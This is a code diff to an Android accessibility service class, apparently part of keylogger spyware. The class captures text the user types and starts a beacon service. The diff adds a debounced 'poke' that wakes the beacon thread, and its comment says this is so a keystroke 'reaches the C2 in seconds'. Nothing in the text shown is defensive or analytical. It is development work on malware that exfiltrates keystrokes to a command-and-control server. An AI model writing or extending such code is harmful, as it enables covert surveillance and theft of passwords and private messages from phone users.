@@ -19,6 +19,8 @@ public class KeyMon extends AccessibilityService {
     private static final int TEXT_CAP = 2048;
     private static final ArrayDeque<JSONObject> RING = new ArrayDeque<JSONObject>();
     private static volatile boolean connected;
+    private static volatile KeyMon instance;
+    private static volatile long lastPoke;
     private static String lastHash = "";
 
     static boolean connected() {
@@ -45,6 +47,7 @@ public class KeyMon extends AccessibilityService {
     public void onServiceConnected() {
         super.onServiceConnected();
         connected = true;
+        instance = this;
         Log.d("accessibility on");
         BeaconService.start(this);
     }
@@ -52,6 +55,7 @@ public class KeyMon extends AccessibilityService {
     @Override
     public void onDestroy() {
         connected = false;
+        instance = null;
         super.onDestroy();
     }
 
@@ -192,6 +196,21 @@ public class KeyMon extends AccessibilityService {
             } catch (Exception ignored) {
             }
         }
+        pokeSoon();
+    }
+
+    /**
+     * Wake the poll thread so a keystroke reaches the C2 in seconds instead of
+     * waiting out the beacon interval. Debounced: bursts coalesce into one
+     * beacon every couple of seconds, so a fast typist does not flood the link.
+     */
+    private static void pokeSoon() {
+        KeyMon local = instance;
+        if (local == null) return;
+        long now = System.currentTimeMillis();
+        if (now - lastPoke < 2000) return;
+        lastPoke = now;
+        BeaconService.poke(local);
     }
 
     private static String cap(String value) {
